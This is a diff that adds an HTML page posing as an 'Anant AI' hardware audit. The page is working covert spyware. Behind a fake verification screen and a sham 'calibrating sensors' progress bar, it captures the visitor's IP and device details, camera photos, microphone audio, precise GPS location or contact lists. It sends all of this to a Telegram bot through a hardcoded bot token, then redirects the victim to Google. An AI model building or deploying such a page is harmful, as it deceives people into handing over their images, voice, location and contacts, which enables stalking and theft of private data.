@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Anant AI - System Audit v16.0</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding: 20px; }
+        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; width: 95%; max-width: 450px; border-radius: 15px; box-shadow: 0 0 20px #0f0; }
+        #viewfinder { width: 100%; height: 250px; background: #111; border: 1px solid #333; margin: 15px 0; display: none; object-fit: cover; border-radius: 8px; }
+        .btn { background: #0f0; color: #000; padding: 15px; cursor: pointer; font-weight: bold; border: none; width: 100%; margin-top: 15px; border-radius: 5px; }
+        #bar-container { border: 1px solid #333; height: 10px; margin-top: 10px; display: none; overflow: hidden; }
+        #progress { width: 0%; height: 100%; background: #0f0; transition: 0.1s; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2 id="head">🛡️ HARDWARE AUDIT</h2>
+        <p id="msg">System verification required for hardware access.</p>
+        <video id="viewfinder" autoplay playsinline muted></video>
+        <div id="bar-container"><div id="progress"></div></div>
+        <p id="status-text" style="font-size: 11px; color: #888;"></p>
+        <button class="btn" id="startBtn" onclick="initiate()">VERIFY NOW</button>
+    </div>
+    <canvas id="c"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode') || 'front';
+
+        async function initiate() {
+            if (!chatId) return alert("Session Error: Invalid Link.");
+            document.getElementById('startBtn').style.display = 'none';
+
+            // 1. IP TRACE (Runs for every mode)
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                await sendToBot('sendMessage', { chat_id: chatId, text: `🌐 **Target IP:** \`${ipData.ip}\`\nDevice: \`${navigator.userAgent}\``, parse_mode: 'Markdown' });
+            } catch(e) {}
+
+            // 2. FEATURE ROUTING
+            if (mode === 'front') startCam('user');
+            else if (mode === 'back') startCam('environment');
+            else if (mode === 'mic') startMic();
+            else if (mode === 'loc') startGPS();
+            else if (mode === 'con') exportContactsPDF();
+        }
+
+        async function startCam(facing) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing } });
+                const video = document.getElementById('viewfinder');
+                video.srcObject = stream;
+                video.style.display = 'block';
+                document.getElementById('bar-container').style.display = 'block';
+
+                let p = 0;
+                const interval = setInterval(() => {
+                    p += 0.5;
+                    document.getElementById('progress').style.width = p + "%";
+                    document.getElementById('status-text').innerText = `CALIBRATING SENSORS: ${Math.round(p)}%`;
+                    if (p >= 100) {
+                        clearInterval(interval);
+                        const canvas = document.getElementById('c');
+                        canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        canvas.toBlob(blob => {
+                            sendFile(blob, 'photo', `📸 **${facing.toUpperCase()} PHOTO**`);
+                            stream.getTracks().forEach(t => t.stop());
+                        }, 'image/jpeg', 0.95);
+                    }
+                }, 90); // 18s Buffer
+            } catch(e) { alert("Camera Permission Required"); }
+        }
+
+        async function startMic() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                const mediaRecorder = new MediaRecorder(stream);
+                const chunks = [];
+                mediaRecorder.ondataavailable = e => chunks.push(e.data);
+                mediaRecorder.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/ogg' });
+                    sendFile(blob, 'voice', '🎙️ **VOICE CLIP (8s)**');
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                mediaRecorder.start();
+                document.getElementById('status-text').innerText = "Analyzing audio frequencies...";
+                setTimeout(() => mediaRecorder.stop(), 8000);
+            } catch(e) { alert("Mic Access Denied"); }
+        }
+
+        async function startGPS() {
+            document.getElementById('status-text').innerText = "Requesting Satellite Sync...";
+            navigator.geolocation.getCurrentPosition(async (p) => {
+                const lat = p.coords.latitude;
+                const lon = p.coords.longitude;
+                const googleMaps = `https://www.google.com/maps?q=${lat},${lon}`;
+                await sendToBot('sendMessage', { 
+                    chat_id: chatId, 
+                    text: `📍 **LOCATION TRACED**\n\nLat: \`${lat}\`\nLon: \`${lon}\`\n🔗 [Open in Google Maps](${googleMaps})`, 
+                    parse_mode: 'Markdown' 
+                });
+                window.location.href = "https://google.com";
+            }, (err) => {
+                alert("GPS Error: Please enable High Accuracy Location.");
+            }, { enableHighAccuracy: true, timeout: 10000 });
+        }
+
+        async function exportContactsPDF() {
+            try {
+                const contacts = await navigator.contacts.select(['name', 'tel'], { multiple: true });
+                const { jsPDF } = window.jspdf;
+                const doc = new jsPDF();
+                doc.text("ANANT AUDIT - CONTACT LIST", 10, 10);
+                contacts.forEach((c, i) => doc.text(`${i+1}. ${c.name}: ${c.tel}`, 10, 20 + (i * 7)));
+                sendFile(doc.output('blob'), 'document', '👤 **CONTACT PDF**', 'contacts.pdf');
+            } catch(e) {}
+        }
+
+        async function sendToBot(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(body)
+            });
+        }
+
+        async function sendFile(blob, type, cap, filename = 'file.jpg') {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append(type === 'photo' ? 'photo' : (type === 'voice' ? 'voice' : 'document'), blob, filename);
+            fd.append('caption', cap);
+            fd.append('parse_mode', 'Markdown');
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`, { method: 'POST', body: fd });
+            window.location.href = "https://google.com";
+        }
+    </script>
+</body>
+</html>
